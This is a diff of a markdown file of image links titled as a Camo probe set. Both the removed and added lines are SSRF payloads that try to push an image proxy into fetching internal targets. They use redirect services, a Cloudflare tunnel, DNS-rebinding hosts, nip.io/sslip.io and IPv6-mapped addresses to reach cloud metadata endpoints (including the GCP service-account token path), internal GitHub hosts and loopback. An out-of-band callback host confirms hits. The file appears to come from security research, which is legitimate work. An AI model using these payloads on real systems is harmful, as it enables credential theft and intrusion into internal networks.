@@ -1,38 +1,30 @@
-# c1-L6 camo probe set 3
+# c1-L6 camo probe set 4 (tunnel redirects)
 
-![bin_pub](https://httpbingo.org/redirect-to?url=http%3A%2F%2Fdccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online%2Fcamo-bingo-pub)
+![tun_ctl](https://fashion-else-jokes-duty.trycloudflare.com/l6-direct-cb1)
 
-![bin_meta](https://httpbingo.org/redirect-to?url=http%3A%2F%2Fmetadata.google.internal%2FcomputeMetadata%2Fv1beta1%2Finstance%2Fservice-accounts%2Fdefault%2Ftoken)
+![tun_redir_pub](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2Fdccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online%2Fcamo-redir-tunnel&code=302&cb=cb1)
 
-![bin_int](https://httpbingo.org/redirect-to?url=http%3A%2F%2Fssrf-target.iad.github.net%2F)
+![tun_redir_pub307](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2Fdccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online%2Fcamo-redir-tunnel307&code=307&cb=cb1)
 
-![gcpmeta](http://metadata.google.internal/computeMetadata/v1beta1/instance/service-accounts/default/token)
+![tun_redir_gcp](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2Fmetadata.google.internal%2FcomputeMetadata%2Fv1beta1%2Finstance%2F&code=302&cb=cb1)
 
-![gcpmeta2](http://metadata.google.internal/computeMetadata/v1beta1/instance/)
+![tun_redir_gcptok](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2Fmetadata.google.internal%2FcomputeMetadata%2Fv1beta1%2Finstance%2Fservice-accounts%2Fdefault%2Ftoken&code=302&cb=cb1)
 
-![gcp_short](http://metadata/computeMetadata/v1beta1/)
+![tun_redir_ssrf](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2Fssrf-target.iad.github.net%2F&code=302&cb=cb1)
 
-![nx](http://l6nx-zzz9.example.invalid/)
+![tun_redir_ssrf307](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2Fssrf-target.iad.github.net%2F&code=307&cb=cb1)
 
-![rbndr_a](http://7f000001.08080808.rbndr.us/camo-rb-a)
+![tun_redir_lo](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2F127.0.0.1%2F&code=302&cb=cb1)
 
-![rbndr_meta](http://a9fea9fe.08080808.rbndr.us/computeMetadata/v1beta1/instance/)
+![tun_redir_meta](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F&code=302&cb=cb1)
 
-![rbndr_aws](http://a9fea9fe.08080808.rbndr.us/latest/meta-data/)
+![tun_redir_nx](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2Fl6nx-zzz9.example.invalid%2F&code=302&cb=cb1)
 
-![nipmeta](http://169.254.169.254.nip.io/latest/meta-data/)
+![tun_redir_example](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2Fexample.com%2F&code=302&cb=cb1)
 
-![sslipmeta](http://169.254.169.254.sslip.io/latest/meta-data/)
+![tun_redir_8888](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2F8.8.8.8%2F&code=302&cb=cb1)
 
-![1ums](http://make-127-0-0-1-rr.1u.ms/camo-1ums)
+![tun_redir_rbndr](https://fashion-else-jokes-duty.trycloudflare.com/redir?to=http%3A%2F%2Fa9fea9fe.08080808.rbndr.us%2FcomputeMetadata%2Fv1beta1%2Finstance%2F&code=302&cb=cb1)
 
-![ssrf443](https://ssrf-target.iad.github.net/)
-
-![gitrpcd](http://gitrpcd.iad.github.net/)
-
-![v6map](http://[::ffff:127.0.0.1]/)
-
-![v6meta](http://[::ffff:169.254.169.254]/)
-
-![nat64](http://[64:ff9b::a9fe:a9fe]/)
+![tun_loop](https://fashion-else-jokes-duty.trycloudflare.com/loop?n=6&to=http%3A%2F%2Fdccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online%2Fcamo-loop-end&code=302&cb=cb1)
 
